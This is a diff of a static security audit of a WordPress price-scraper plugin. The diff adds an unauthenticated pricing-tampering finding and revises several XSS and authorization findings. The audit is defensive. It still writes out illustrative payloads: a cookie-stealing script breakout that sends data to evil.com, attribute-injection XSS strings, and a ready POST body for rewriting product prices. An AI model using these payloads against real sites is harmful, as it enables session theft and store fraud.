@@ -2,7 +2,7 @@
 
 **Date:** 2026-12-27
 **Branch:** `chore/technical-audit-roadmap`
-**HEAD:** `f6e59f4a`
+**HEAD:** `ed0fee53`
 **Scope:** Static security audit of all 17 PHP source files in the Ani Torob Scraper plugin.
 **Method:** Source-code reading only. No log file contents inspected. No live-site testing.
 
@@ -10,11 +10,11 @@
 
 ## 1. Executive Summary
 
-The plugin has **13 security findings** ranging from Critical to Informational. The most severe is an unauthenticated AJAX endpoint (`torob_test_scraper_ajax`) that allows any logged-in user to trigger outbound HTTP requests through the configured proxy and inject arbitrary strings into the log file, creating a stored XSS vector against administrators.
+The plugin has **14 security findings** ranging from Critical to Informational. The most severe is an **unauthenticated POST handler** in `dashboard-page.php` that executes on every request (including frontend) and allows modification of product and variation metadata — including pricing and currency-mode fields — with no authentication, nonce, or capability check.
 
 | Severity | Count |
 |----------|-------|
-| Critical | 1 |
+| Critical | 2 |
 | High | 2 |
 | Medium | 5 |
 | Low | 3 |
@@ -22,11 +22,12 @@ The plugin has **13 security findings** ranging from Critical to Informational. 
 
 **Key themes:**
 
+- **Unauthenticated meta modification:** A top-level POST handler in `dashboard-page.php` is reachable on any POST request without any access control.
 - **Missing authorization:** 7 of 15 AJAX handlers lack `current_user_can()` checks; 1 lacks both nonce and capability.
 - **Output escaping gaps:** Log data is injected into a JavaScript context and rendered as raw HTML in the "load more" path. Crawler service fields are rendered without `esc_attr()`.
 - **CSRF exposure:** The main products form and one AJAX handler lack nonce verification.
-- **Filesystem risk:** Log files are written to the plugin's `admin/` directory, which is web-accessible by default.
-- **SSRF surface:** User-supplied URLs are passed to the proxy without `wp_http_validate_url()`. Mitigated by the proxy architecture but not eliminated.
+- **Filesystem risk:** Log files are written to the plugin's `admin/` directory (source-confirmed placement; HTTP accessibility is environment-dependent).
+- **SSRF surface:** User-supplied URLs are passed to a third-party proxy without `wp_http_validate_url()`. Direct WordPress SSRF is not possible; proxy-side behavior is unverified.
 
 No SQL injection was found. All raw `$wpdb` queries use static SQL with only `{$wpdb->table}` interpolation.
 
@@ -58,7 +59,21 @@ No SQL injection was found. All raw `$wpdb` queries use static SQL with only `{$
 
 ### 2.3 Evidence Standard
 
+| Label | Meaning |
+|-------|---------|
+| `[STATIC CODE EVIDENCE]` | Finding is based on source-code reading only. The code path, missing checks, and data flow are confirmed by reading the relevant files. No runtime execution or HTTP request was performed. |
+| `[LIVE-VERIFIED]` | Finding was verified against a running site. (Not used in this audit.) |
+| `[UNVERIFIED]` | The finding depends on a condition that could not be confirmed from source code alone (e.g., server configuration, third-party service behavior). |
 
+**Confidence levels:**
+- **VERIFIED** — The code path and missing control are confirmed by source reading. The vulnerability exists in the code as written.
+- **VERIFIED / UNVERIFIED** — The code-level issue is confirmed, but the real-world exploitability depends on an external factor (e.g., server configuration for file access, proxy service behavior for SSRF).
+
+**Prohibitions observed:**
+- No log file contents were read, searched, or inspected.
+- No HTTP requests were made to the production site.
+- No exploitation or proof-of-concept testing was performed.
+- No database queries were executed.
 ---
 
 ## 3. AJAX Handler Security Matrix
@@ -99,12 +114,18 @@ All nonces are created via `wp_localize_script()` in `torob-scraper.php` (lines 
 
 ```php
 add_action('wp_ajax_torob_test_scraper_ajax', function () {
-    $test_url = $_POST['test_url'] ?? '';
-    $price = torob_scraper_get_price($test_url, 'test');
-    if ($price > 0) {
-        wp_send_json_success(['price' => $price]);
+    if (empty($_POST['test_url'])) {
+        wp_send_json_error(['message' => 'لینک ارسال نشده است.']);
+    }
+
+    require_once TOROB_SCRAPER_PATH . 'includes/scraper.php';
+
+    $price = torob_scraper_get_price(trim($_POST['test_url']));
+
+    if ($price) {
+        wp_send_json_success(['price' => number_format($price)]);
     } else {
-        wp_send_json_error('قیمت یافت نشد');
+        wp_send_json_error(['message' => 'عدم دریافت قیمت از سرویس فعال.']);
     }
 });
 ```
@@ -115,13 +136,13 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 |---------|--------|
 | `check_ajax_referer()` / `wp_verify_nonce()` | ❌ Absent |
 | `current_user_can()` | ❌ Absent |
-| Input validation on `$test_url` | ❌ Absent (no `esc_url_raw()`, no `wp_http_validate_url()`, no scheme check) |
+| Input validation on `$_POST['test_url']` | ⚠️ Partial — `empty()` check and `trim()` only; no `esc_url_raw()`, no `wp_http_validate_url()`, no scheme check |
 | Rate limiting | ❌ Absent |
 
 **Attack surface:**
 
 1. **Unrestricted outbound HTTP:** Any authenticated user (role: subscriber or above) can send an arbitrary string as `test_url`. This string is passed to `torob_scraper_get_price()` which constructs a `wp_remote_get()` request to the configured proxy service with the attacker-controlled URL as a query parameter.
-2. **Log injection → Stored XSS:** The raw `$test_url` value is written to `admin/torob-scraper-log.txt` (via `scraper.php` line 104). The log is rendered in `dashboard-logs-tab.php` where the "load more" JavaScript path injects log lines into the DOM as raw HTML (§7.2).
+2. **Log injection → Stored XSS:** The raw `$_POST['test_url']` value (trimmed only) is written to `admin/torob-scraper-log.txt` (via `scraper.php` line 104). The log is rendered in `dashboard-logs-tab.php` where the "load more" JavaScript path injects log lines into the DOM as raw HTML (§7.2).
 3. **Proxy abuse / DoS:** Repeated calls consume proxy service resources (request quota, rate limits).
 
 
@@ -169,14 +190,14 @@ $price = torob_scraper_get_price($torob_url);
 - Restrict to `https://` scheme
 - Restrict to specific hosts (e.g., `torob.com`)
 - Block internal/private IP ranges (`127.0.0.1`, `10.x.x.x`, `192.168.x.x`, `169.254.x.x`)
-- Block `file://`, `gopher://`, or other non-HTTP schemes (though `wp_remote_get()` only supports `http`/`https`)
 
-**Mitigating factor:** The URL is not fetched directly. It is passed as a query parameter to the configured proxy service. The proxy performs the actual fetch. This means:
-- Direct SSRF against the WordPress server's network is **not possible**.
-- The proxy service could potentially be abused to scan networks it has access to, but this is a third-party service risk.
-- An attacker with `edit_products` capability could use the endpoint to make the proxy fetch arbitrary URLs, consuming proxy resources.
+**Architecture distinction:** The URL is NOT fetched by WordPress. It is passed as a query parameter to the configured third-party proxy service (`$active_service['url'] . 'api/proxy?url=' . urlencode($url)`). The proxy performs the actual HTTP fetch.
 
-**Residual risk:** LOW (mitigated by proxy architecture). The `edit_products` capability requirement further limits the attack surface to shop managers and administrators.
+- **Direct WordPress SSRF:** NOT possible. `wp_remote_get()` is called only against the proxy's own URL, not against user-supplied URLs.
+- **Proxy-side SSRF:** The proxy service receives the user-supplied URL and fetches it. Whether the proxy validates or restricts the target URL is **unverified** (third-party service, source not available).
+- **Resource abuse:** An attacker with `edit_products` capability could make the proxy fetch arbitrary URLs, consuming proxy resources.
+
+**Residual risk:** LOW for direct SSRF (architecturally impossible). Proxy-side behavior is `[UNVERIFIED]`. The `edit_products` capability requirement limits the attack surface to shop managers and administrators.
 
 ---
 
@@ -184,14 +205,16 @@ $price = torob_scraper_get_price($torob_url);
 
 ### 5.1 Raw `$wpdb` Query Inventory
 
-| # | File | Line | Query | User Input? | `prepare()`? | Risk |
-|---|------|------|-------|-------------|-------------|------|
-| 1 | `ajax-handler.php` | 8 | `SELECT option_value FROM {$wpdb->options} WHERE option_name = 'mnswmc_currency_rates'` | No | No | None |
-| 2 | `min-prices.php` | 12 | `SELECT option_value FROM {$wpdb->options} WHERE option_name = 'mnswmc_currency_rates'` | No | No | None |
-| 3 | `min-prices.php` | 44 | `SELECT ID FROM {$wpdb->posts} WHERE post_type = 'product' AND post_status = 'publish'` | No | No | None |
-| 4 | `min-prices.php` | 100 | `SELECT ID FROM {$wpdb->posts} WHERE post_type = 'product' AND post_status = 'publish'` | No | No | None |
-| 5 | `min-prices.php` | 149 | `SELECT ID FROM {$wpdb->posts} WHERE post_type = 'product' AND post_status = 'publish'` | No | No | None |
-| 6 | `dashboard-general-tab.php` | 10 | `SELECT option_value FROM {$wpdb->options} WHERE option_name = 'mnswmc_currency_rates'` | No | No | None |
+| # | File | Line | Method | Query (abbreviated) | User Input? |
+|---|------|------|--------|---------------------|-------------|
+| 1 | `admin/ajax-handler.php` | 8 | `get_row()` | `SELECT ID, post_title FROM {$wpdb->posts} WHERE post_type = 'mnswmc' AND post_status = 'publish' ORDER BY ID ASC LIMIT 1` | No |
+| 2 | `includes/min-prices.php` | 42 | `get_col()` | `SELECT ID FROM {$wpdb->posts} WHERE post_type IN ('product', 'product_variation') AND post_status = 'publish'` | No |
+| 3 | `includes/min-prices.php` | 102 | `get_results()` | `SELECT p.ID, pm1.meta_value, pm2.meta_value, pm3.meta_value FROM {$wpdb->posts} p LEFT JOIN {$wpdb->postmeta} pm1...pm3... WHERE p.post_type IN ('product','product_variation')` | No |
+| 4 | `includes/min-prices.php` | 157 | `get_results()` | `SELECT p.ID, pm1.meta_value, pm2.meta_value FROM {$wpdb->posts} p LEFT JOIN {$wpdb->postmeta} pm1...pm2... WHERE p.post_type IN ('product','product_variation')` | No |
+
+**Total: 4 raw `$wpdb` queries.** All use static SQL with only `{$wpdb->table}` interpolation. No user-supplied values are interpolated into any query.
+
+> **Note:** `includes/min-prices.php` line 10 uses `get_option('mnswmc_currency_rates')` (WordPress Options API), not a raw `$wpdb` query. `admin/dashboard-general-tab.php` uses `get_posts()` (WordPress API), not raw `$wpdb`.
 
 ### 5.2 Assessment
 
@@ -230,7 +253,7 @@ WordPress applies magic quotes to `$_POST` data. Best practice is to call `wp_un
 | `dashboard-page.php` form save (line 12) | `esc_url_raw()` | No `wp_http_validate_url()`, no host allowlist |
 | `meta-box.php` product save (line 131) | `esc_url_raw()` | No `wp_http_validate_url()`, no host allowlist |
 | `rest-api.php` (line 14) | `esc_url_raw()` | No `wp_http_validate_url()`, no host allowlist |
-| `ajax-handler.php` `torob_test_scraper_ajax` (line 532) | **None** | No sanitization at all |
+| `ajax-handler.php` `torob_test_scraper_ajax` (line 538) | `trim()` + `empty()` check | No `esc_url_raw()`, no `wp_http_validate_url()`, no host allowlist |
 | `dashboard-crawler-tab.php` service URL (line 22) | `esc_url_raw()` | No `wp_http_validate_url()` |
 
 **Note:** The Torob URL is expected to point to `torob.com` product pages. No host allowlist is enforced. This is by design (the proxy handles the fetch) but means a misconfigured or malicious URL could cause the proxy to fetch unexpected content.
@@ -285,8 +308,10 @@ $tbody.append(html);
 ```
 Log fields are interpolated into an HTML template string and inserted via jQuery `.append()` (innerHTML). Any HTML in log data executes.
 
-**Attack chain (combined with SEC-001):**
-1. Attacker (any logged-in user) calls `torob_test_scraper_ajax` with `test_url = <img src=x onerror=alert(document.cookie)>`
+**Attack chain (combined with SEC-001 or SEC-014):**
+1. Attacker injects a crafted string into the log file:
+   - Via SEC-001: Any authenticated user calls `torob_test_scraper_ajax` with `test_url = <img src=x onerror=alert(document.cookie)>`
+   - Via SEC-014: Unauthenticated POST to any URL with `torob_link[123]=<payload>` (the URL is logged when the scraper processes it)
 2. `torob_scraper_get_price()` logs the raw string to `torob-scraper-log.txt` (scraper.php line 104)
 3. Admin opens Logs tab, clicks "Load More" (triggers JS path for logs 51+)
 4. Malicious HTML injected into DOM → JavaScript executes in admin's session
@@ -371,13 +396,27 @@ The debug mode toggle form **does** have a nonce (`wp_nonce_field('save_debug_mo
 
 ### 10.1 `admin_notices` Hook — DB Query on Every Admin Page
 
-**File:** `admin/dashboard-general-tab.php` lines 8–15
+**File:** `admin/ajax-handler.php` lines 4–27
 
 ```php
-add_action('admin_notices', function() {
+add_action('admin_notices', function () {
     global $wpdb;
-    $rates = $wpdb->get_var("SELECT option_value FROM {$wpdb->options} WHERE option_name = 'mnswmc_currency_rates'");
-    // ...
+
+    $currency_post = $wpdb->get_row("
+        SELECT ID, post_title 
+        FROM {$wpdb->posts} 
+        WHERE post_type = 'mnswmc' 
+          AND post_status = 'publish'
+        ORDER BY ID ASC
+        LIMIT 1
+    ");
+
+    if ($currency_post) {
+        $rate = get_post_meta($currency_post->ID, '_mnswmc_currency_value', true);
+        // ... renders notice ...
+    } else {
+        // ... renders warning ...
+    }
 });
 ```
 
@@ -403,45 +442,69 @@ The `torob_scraper_debug_mode` option is checked with three different values acr
 
 | ID | Severity | Confidence | Title | Location |
 |----|----------|------------|-------|----------|
-| SEC-001 | **Critical** | VERIFIED | Unauthenticated AJAX: `torob_test_scraper_ajax` — no nonce, no capability, no input validation | `admin/ajax-handler.php:531–545` |
-| SEC-002 | **High** | VERIFIED | Stored XSS via "Load More" JS in logs tab — log data rendered as raw HTML | `admin/dashboard-logs-tab.php:100–128` |
-| SEC-003 | **High** | VERIFIED | 6 AJAX handlers missing `current_user_can()` — defense-in-depth failure | `admin/ajax-handler.php:548,595,675,768,783,798` |
+| SEC-001 | **High** | VERIFIED | Missing nonce and capability check on `torob_test_scraper_ajax` | `admin/ajax-handler.php:531–545` |
+| SEC-002 | **High** | VERIFIED | Stored XSS via "Load More" JS — script context breakout + HTML attribute injection | `admin/dashboard-logs-tab.php:100–128` |
+| SEC-003 | **High** | VERIFIED | 6 AJAX handlers missing `current_user_can()` | `admin/ajax-handler.php:548,595,675,768,783,798` |
 | SEC-004 | **Medium** | VERIFIED | CSRF: `torob_scraper_delete_cron_job` has capability but no nonce | `admin/ajax-handler.php:724–735` |
 | SEC-005 | **Medium** | VERIFIED | CSRF: Dashboard products form has no nonce | `admin/dashboard-page.php:1–120` |
-| SEC-006 | **Medium** | VERIFIED | Log files in web-accessible plugin directory | `admin/torob-scraper-log.txt`, `admin/torob-scraper-debug.txt` |
+| SEC-006 | **Medium** | VERIFIED/UNVERIFIED | Log files in plugin `admin/` dir (placement confirmed; HTTP access unverified) | `admin/torob-scraper-log.txt` |
 | SEC-007 | **Medium** | VERIFIED | Crawler service name/URL rendered without `esc_attr()` | `admin/dashboard-crawler-tab.php:44–45` |
-| SEC-008 | **Medium** | VERIFIED | REST API `torob_url` — no `wp_http_validate_url()` or host restriction | `includes/rest-api.php:14` |
+| SEC-008 | **Low** | VERIFIED/UNVERIFIED | REST API `torob_url` — no `wp_http_validate_url()` (proxy-side unverified) | `includes/rest-api.php:14` |
 | SEC-009 | **Low** | VERIFIED | `$_POST` accessed without `wp_unslash()` in 5 files | Multiple |
-| SEC-010 | **Low** | VERIFIED | Raw `$wpdb` queries without `prepare()` (static SQL — no injection) | `min-prices.php`, `ajax-handler.php`, `dashboard-general-tab.php` |
-| SEC-011 | **Low** | VERIFIED | Minor output escaping gaps in `dashboard-products-table.php` and `variation-row-renderer.php` | Multiple |
-| SEC-012 | **Informational** | VERIFIED | No `wp_http_validate_url()` on proxy service URLs in crawler settings | `admin/dashboard-crawler-tab.php:22` |
-| SEC-013 | **Informational** | VERIFIED | `admin_notices` hook executes DB query on every admin page load | `admin/dashboard-general-tab.php:8–15` |
+| SEC-010 | **Low** | VERIFIED | Raw `$wpdb` without `prepare()` (4 queries, static SQL) | `min-prices.php`, `ajax-handler.php` |
+| SEC-011 | **Low** | VERIFIED | Minor output escaping gaps | Multiple |
+| SEC-012 | **Informational** | VERIFIED | No `wp_http_validate_url()` on proxy service URLs | `admin/dashboard-crawler-tab.php:22` |
+| SEC-013 | **Informational** | VERIFIED | `admin_notices` hook in `ajax-handler.php` — DB query on every admin page | `admin/ajax-handler.php:4–27` |
+| SEC-014 | **Critical** | VERIFIED | Unauthenticated POST handler — arbitrary product meta modification | `admin/dashboard-page.php:5–215` |
 
 ---
 
 ## 12. Finding Details
 
-### SEC-001: Unauthenticated AJAX Endpoint
+### SEC-001: Missing Nonce and Capability Check on AJAX Handler
 
 | Field | Value |
 |-------|-------|
-| **Severity** | Critical |
+| **Severity** | High |
 | **Confidence** | VERIFIED `[STATIC CODE EVIDENCE]` |
 | **Location** | `admin/ajax-handler.php` lines 531–545 |
-| **CWE** | CWE-306 (Missing Authentication for Critical Function), CWE-20 (Improper Input Validation) |
+| **CWE** | CWE-352 (CSRF), CWE-862 (Missing Authorization), CWE-20 (Improper Input Validation) |
 
-**Evidence:** The handler is registered via `add_action('wp_ajax_torob_test_scraper_ajax', ...)` with no `check_ajax_referer()`, no `current_user_can()`, and no input validation on `$_POST['test_url']`.
+**Evidence:** The handler is registered via `add_action('wp_ajax_torob_test_scraper_ajax', ...)` — the `wp_ajax_` prefix means it requires a logged-in user (WordPress AJAX routing). However, the handler contains:
+- No `check_ajax_referer()` (no nonce verification)
+- No `current_user_can()` (no capability check)
+- No URL validation beyond `empty()` check
+
+The actual source code (lines 531–545):
+```php
+add_action('wp_ajax_torob_test_scraper_ajax', function () {
+    if (empty($_POST['test_url'])) {
+        wp_send_json_error(['message' => 'لینک ارسال نشده است.']);
+    }
+
+    require_once TOROB_SCRAPER_PATH . 'includes/scraper.php';
+
+    $price = torob_scraper_get_price(trim($_POST['test_url']));
+
+    if ($price) {
+        wp_send_json_success(['price' => number_format($price)]);
+    } else {
+        wp_send_json_error(['message' => 'عدم دریافت قیمت از سرویس فعال.']);
+    }
+});
+```
 
 **Scenario:**
 1. Attacker has any WordPress account (subscriber role sufficient).
 2. Attacker sends `POST /wp-admin/admin-ajax.php` with `action=torob_test_scraper_ajax&test_url=<payload>`.
-3. The plugin calls `torob_scraper_get_price($payload, 'test')` which makes an outbound HTTP request to the proxy.
-4. The raw payload is logged to `torob-scraper-log.txt`.
+3. The plugin calls `torob_scraper_get_price(trim($_POST['test_url']))` which makes an outbound HTTP request to the configured proxy.
+4. The raw payload (trimmed only) is logged to `torob-scraper-log.txt` as the URL field.
 
 **Impact:**
-- Unrestricted outbound HTTP through proxy (resource abuse, potential proxy-side SSRF).
+- Any authenticated user (including subscribers) can trigger outbound HTTP requests through the proxy.
 - Log injection enabling stored XSS (see SEC-002).
 - No rate limiting — potential DoS on proxy service.
+- CSRF: A malicious page could trigger this on behalf of a logged-in admin.
 
 **Recommendation:**
 ```php
@@ -458,6 +521,77 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 });
 ```
 
+### SEC-014: Unauthenticated POST Handler — Arbitrary Product Meta Modification
+
+| Field | Value |
+|-------|-------|
+| **Severity** | Critical |
+| **Confidence** | VERIFIED `[STATIC CODE EVIDENCE]` |
+| **Location** | `admin/dashboard-page.php` lines 5–215 |
+| **CWE** | CWE-306 (Missing Authentication for Critical Function), CWE-862 (Missing Authorization), CWE-352 (CSRF) |
+
+**Evidence:**
+
+`torob-scraper.php` line 20 unconditionally includes the file:
+```php
+require_once TOROB_SCRAPER_PATH . 'admin/dashboard-page.php';
+```
+
+This executes on **every** WordPress request (frontend, admin, AJAX, REST, cron) because WordPress loads all active plugins during the `plugins_loaded` phase before any authentication or routing.
+
+`dashboard-page.php` line 5 contains a top-level (not function-wrapped) POST handler:
+```php
+if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['torob_link'])) {
+```
+
+There is **no** `is_admin()` check, **no** `is_user_logged_in()` check, **no** `current_user_can()` check, **no** `check_admin_referer()` / `wp_verify_nonce()`, and **no** other access control anywhere in the execution path.
+
+**Affected metadata keys (all modifiable by unauthenticated attacker):**
+
+| Meta Key | Line(s) | Impact |
+|----------|---------|--------|
+| `_torob_scraper_link` | 13 | Sets arbitrary Torob URL on any product |
+| `_torob_scraper_discount` | 29, 151 | Sets arbitrary discount (Toman) on products/variations |
+| `_torob_price_type` | 36 | Changes pricing mode |
+| `_torob_scraper_min_price` | 64, 74, 100, 141 | Sets arbitrary minimum price (Toman) — can be 0 or 1 |
+| `_torob_scraper_min_price_currency` | 57, 81, 113, 128 | Sets arbitrary minimum price (currency) |
+| `_mnswmc_active` | 163, 209 | Activates/deactivates currency mode on any product |
+| `_mnswmc_currency_id` | 170 | Sets which currency a product uses |
+| `_mnswmc_dependence_type` | 178 | Sets currency dependence type |
+| `_mnswmc_regular_price` | 202 | Sets the actual selling price in currency (if not already set) |
+
+**Attack scenario:**
+1. Attacker sends an unauthenticated POST request to any URL on the WordPress site (e.g., `POST https://site.com/`).
+2. POST body: `torob_link[13143]=http://evil.com&torob_min[13143]=1&torob_price_type[13143]=currency`
+3. WordPress loads plugins → `torob-scraper.php` → `dashboard-page.php` → handler executes.
+4. Product 13143 now has: Torob link = `http://evil.com`, min price = 1 Toman, price type = currency, `_mnswmc_active` = `yes`.
+5. The product's pricing is now compromised.
+
+**Prerequisites:**
+- None. No authentication, no session, no cookie required.
+- Attacker must know or guess valid product/variation IDs (sequential integers, easily enumerable).
+
+**Impact:**
+- **Pricing manipulation:** Set min price to 0 or 1 Toman, making products nearly free.
+- **Currency mode hijack:** Activate currency mode on Toman products.
+- **Data integrity:** Overwrite Torob links, discounts, and price types on any product.
+- **Business impact:** Revenue loss, customer confusion, potential financial damage.
+
+**Recommendation:**
+```php
+if (
+    is_admin()
+    && $_SERVER['REQUEST_METHOD'] === 'POST'
+    && isset($_POST['torob_link'])
+    && check_admin_referer('torob-scraper-dashboard', 'nonce')
+    && current_user_can('manage_options')
+) {
+    // ... existing handler code ...
+}
+```
+
+Or better: move the handler into a proper `admin_post_` hook or AJAX handler with full security checks.
+
 
 ### SEC-002: Stored XSS via Log "Load More" JavaScript
 
@@ -468,9 +602,37 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 | **Location** | `admin/dashboard-logs-tab.php` lines 100–128 |
 | **CWE** | CWE-79 (XSS) |
 
-**Evidence:** Line 103 embeds log data into JS via `json_encode()` without `JSON_HEX_TAG`. Lines 113–121 interpolate log fields into an HTML template string and insert via `$tbody.append(html)` (innerHTML).
+**Evidence:** Two distinct injection vectors exist in the "load more" JavaScript:
 
-**Scenario:** See SEC-001 attack chain. The XSS triggers when an admin views logs beyond the first 50 entries.
+**Vector A — Script Context Breakout (line 103):**
+```php
+const allLogs = <?php echo json_encode(array_values($recent_logs)); ?>;
+```
+`json_encode()` without `JSON_HEX_TAG` does not escape `<` or `>`. If any log entry contains the literal string `</script>`, the JSON output breaks out of the `<script>` block, allowing arbitrary JavaScript/HTML injection into the admin page.
+
+**Vector B — HTML Attribute/DOM Injection (lines 113–121):**
+```javascript
+const html = `
+    <tr>
+        <td>${parts[0]}</td>
+        <td>${parts[1]}</td>
+        <td><a href="${parts[2]}" target="_blank">مشاهده</a></td>
+        <td>${parts[3]}</td>
+        <td>${parts[4]}</td>
+        <td>${Number(parts[5]).toLocaleString()}</td>
+    </tr>`;
+$tbody.append(html);
+```
+`parts[2]` (the URL field) is interpolated into an `href` attribute without escaping. A URL containing `"` breaks out of the attribute. `parts[0]`, `parts[1]`, `parts[3]`, `parts[4]` are in text-content positions and would render any HTML they contain.
+
+**Illustrative payloads (not executed):**
+- Vector A: A log entry containing `</script><script>document.location='https://evil.com/?c='+document.cookie</script>`
+- Vector B: A URL field containing `x" onmouseover="alert(document.cookie)` → produces `<a href="x" onmouseover="alert(document.cookie)" target="_blank">`
+
+**Scenario:**
+1. Attacker injects a crafted string into the log file (via SEC-001 or SEC-014).
+2. An admin navigates to the Logs tab and clicks "Load More" (or the page loads with >50 entries).
+3. The JavaScript renders the malicious log entry, executing the injected code in the admin's browser session.
 
 **Impact:** Full admin session compromise — cookie theft, session hijacking, arbitrary admin actions.
 
@@ -479,7 +641,7 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 2. Replace innerHTML template with DOM API (`document.createElement()`, `.textContent`).
 3. Or render all logs server-side with `esc_html()`/`esc_url()`.
 
-**Dependencies:** SEC-001 (input vector)
+**Dependencies:** SEC-001 or SEC-014 (input vector to get malicious data into the log file)
 
 ### SEC-003: Missing Capability Checks on 6 AJAX Handlers
 
@@ -533,20 +695,22 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 **Mitigating factors:** SameSite=Lax cookies, `manage_options` page access.
 
 
-### SEC-006: Log Files in Web-Accessible Directory
+### SEC-006: Log Files in Plugin `admin/` Directory
 
 | Field | Value |
 |-------|-------|
 | **Severity** | Medium |
-| **Confidence** | VERIFIED `[STATIC CODE EVIDENCE]` |
+| **Confidence** | VERIFIED `[STATIC CODE EVIDENCE]` for file placement; `[UNVERIFIED]` for HTTP accessibility |
 | **Location** | `admin/torob-scraper-log.txt`, `admin/torob-scraper-debug.txt` |
 | **CWE** | CWE-538 (Insertion of Sensitive Info into Externally-Accessible File) |
 
-**Evidence:** Log files written to `__DIR__` (plugin `admin/` dir). Debug file link at `dashboard-logs-tab.php:55` uses `plugins_url()`.
+**Evidence:** Log files are written to `__DIR__ . '/../admin/torob-scraper-log.txt'` (source-confirmed). The debug file link at `dashboard-logs-tab.php:55` uses `plugins_url()` to generate a URL, implying the developer expects the file to be web-accessible.
 
-**Impact:** Information disclosure if server allows direct file access.
+**Important distinction:** The source code confirms the files are placed in the plugin's `admin/` directory. Whether this directory is actually accessible via HTTP depends on the server configuration (Apache `mod_autoindex`, `.htaccess` rules, hosting provider defaults). This is **not** a confirmed public-access vulnerability without runtime evidence.
 
-**Recommendation:** Add `admin/.htaccess` with `Require all denied`. Or move logs to `WP_CONTENT_DIR`.
+**Impact:** Information disclosure (log contents include URLs, timestamps, service names) IF the server allows direct file access to the plugin directory.
+
+**Recommendation:** Add `admin/.htaccess` with `Require all denied`. Or move logs to `WP_CONTENT_DIR` (outside the plugin directory).
 
 ### SEC-007: Crawler Service Fields Without `esc_attr()`
 
@@ -567,26 +731,28 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 
 | Field | Value |
 |-------|-------|
-| **Severity** | Medium |
+| **Severity** | Low |
 | **Confidence** | VERIFIED `[STATIC CODE EVIDENCE]` |
 | **Location** | `includes/rest-api.php` line 14 |
-| **CWE** | CWE-918 (SSRF) |
+| **CWE** | CWE-918 (SSRF) — proxy-side only, `[UNVERIFIED]` |
 
 **Evidence:** `torob_url` sanitized with `esc_url_raw()` but not `wp_http_validate_url()`. No host restriction.
 
-**Mitigating factor:** Proxy architecture prevents direct SSRF. `edit_products` capability required.
+**Important distinction:** The URL is passed to a third-party proxy service, not fetched by WordPress. Direct WordPress SSRF is architecturally impossible. Whether the proxy service itself is vulnerable to SSRF is `[UNVERIFIED]` (third-party service, source not available).
 
-**Recommendation:** Add `wp_http_validate_url()` check. Consider host allowlist.
+**Mitigating factors:** Proxy architecture prevents direct SSRF. `edit_products` capability required.
+
+**Recommendation:** Add `wp_http_validate_url()` check. Consider host allowlist. Verify proxy-side URL validation.
 
 ### SEC-009 through SEC-013: Low / Informational
 
 | ID | Summary | Recommendation |
 |----|---------|----------------|
 | SEC-009 | `wp_unslash()` missing before `$_POST` access (5 files) | Add `wp_unslash()` at handler entry |
-| SEC-010 | Raw `$wpdb` without `prepare()` (static SQL, no injection) | Use `prepare()` for consistency |
+| SEC-010 | Raw `$wpdb` without `prepare()` (4 queries, static SQL, no injection) | Use `prepare()` for consistency |
 | SEC-011 | Minor `esc_attr()`/`esc_url()` gaps in table rendering | Add escaping to dynamic attributes |
 | SEC-012 | No `wp_http_validate_url()` on proxy service URLs | Add validation on save |
-| SEC-013 | DB query on every admin page via `admin_notices` | Scope to dashboard page or use `get_option()` |
+| SEC-013 | `admin_notices` hook in `admin/ajax-handler.php` lines 4–27 executes a DB query on every admin page load | Scope to dashboard page or cache the result |
 
 ---
 
@@ -594,7 +760,7 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 
 | Priority | Findings | Effort | Risk Reduction |
 |----------|----------|--------|----------------|
-| **P0 — Immediate** | SEC-001, SEC-002 | ~2 hours | Eliminates Critical + High XSS chain |
+| **P0 — Immediate** | SEC-014, SEC-001, SEC-002 | ~3 hours | Eliminates unauthenticated meta modification + XSS chain |
 | **P1 — This Sprint** | SEC-003, SEC-004, SEC-005 | ~1 hour | Closes authorization + CSRF gaps |
 | **P2 — Next Sprint** | SEC-006, SEC-007, SEC-008 | ~2 hours | Hardens filesystem, output, and URL validation |
 | **P3 — Backlog** | SEC-009, SEC-010, SEC-011, SEC-012, SEC-013 | ~3 hours | Code quality and defense-in-depth |
@@ -605,12 +771,12 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 
 | Impact \ Likelihood | Rare | Possible | Likely |
 |---------------------|------|----------|--------|
-| **Critical** (session compromise) | — | SEC-001+002 chain | — |
-| **High** (privilege escalation) | — | SEC-003 (if nonce leaked) | — |
-| **Medium** (data tampering / info disclosure) | SEC-006 | SEC-004, SEC-005, SEC-007, SEC-008 | — |
-| **Low** (code quality) | SEC-009–013 | — | — |
+| **Critical** (pricing/data compromise) | — | SEC-014 (unauthenticated) | SEC-014 (if product IDs known) |
+| **High** (session compromise) | — | SEC-001+002 chain | — |
+| **Medium** (data tampering / info disclosure) | SEC-006 | SEC-004, SEC-005, SEC-007 | — |
+| **Low** (code quality) | SEC-008–013 | — | — |
 
-**Overall risk rating: HIGH** — driven by the SEC-001 → SEC-002 chain which enables stored XSS against administrators with only a subscriber-level account.
+**Overall risk rating: CRITICAL** — driven by SEC-014 (unauthenticated product meta modification) which requires no authentication and can directly impact store pricing and revenue. The SEC-001 → SEC-002 chain (stored XSS) is the second-highest priority.
 
 ---
 
@@ -646,8 +812,10 @@ add_action('wp_ajax_torob_test_scraper_ajax', function () {
 
 ## 17. Conclusion
 
-The plugin has a **critical security gap** in the `torob_test_scraper_ajax` endpoint that, combined with the unescaped "load more" JavaScript in the logs tab, creates a viable stored XSS attack chain against administrators. This is the highest-priority remediation item.
+The plugin has a **critical unauthenticated vulnerability** (SEC-014) in `dashboard-page.php` where a top-level POST handler executes on every request without any access control, allowing unauthenticated modification of product and variation metadata including pricing fields. This is the highest-priority remediation item.
 
-The remaining findings are defense-in-depth gaps (missing capability checks, missing nonces, missing output escaping) that individually have lower exploitability but collectively weaken the security posture. None represent a standalone critical vulnerability.
+The second-highest priority is the SEC-001 → SEC-002 chain: the `torob_test_scraper_ajax` handler (missing nonce and capability) enables log injection, which the unescaped "load more" JavaScript in the logs tab renders as executable code — a viable stored XSS attack against administrators.
 
-No SQL injection, no arbitrary file write, no remote code execution, and no authentication bypass were identified.
